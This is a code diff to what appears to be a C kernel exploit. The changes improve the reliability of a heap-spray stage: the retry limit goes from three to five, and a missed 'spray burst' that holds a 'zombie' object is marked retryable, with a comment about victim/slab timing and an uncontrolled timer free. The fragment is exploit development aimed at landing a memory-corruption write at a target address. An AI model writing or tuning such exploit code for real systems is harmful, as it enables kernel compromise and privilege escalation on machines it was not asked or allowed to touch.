@@ -1281,7 +1281,7 @@ static int stage_write(unsigned long long target, int mode,
 {
     struct plant_res r;
 
-    for (int attempt = 1; attempt <= 3; attempt++)
+    for (int attempt = 1; attempt <= 5; attempt++)
     {
         memset(&r, 0, sizeof(r));
         logf("[+] stage %s target=%#llx mode=%s attempt=%d\n", what, target,
@@ -1746,8 +1746,18 @@ static void run_plant(unsigned long long target, int tag, int mode,
          tag, free_seen, hit, now_ms() - t1);
     if (!hit)
     {
-        logf("[-] plant%d burst missed; holding zombie\n", tag);
+        /*
+         * A missed spray burst means this victim/slab timing did not
+         * land. The zombie must stay held (reaping it would free the
+         * timer in an uncontrolled state), but the stage is retryable
+         * with a fresh victim. Previously this returned without
+         * res->retry, so stage_write() gave up immediately and the
+         * caller parked forever even though a fresh attempt could win.
+         */
+        logf("[-] plant%d burst missed; holding zombie (retryable)\n", tag);
         g_held++;
+        res->retry = 1;
+        free(payload);
         return;
     }
 
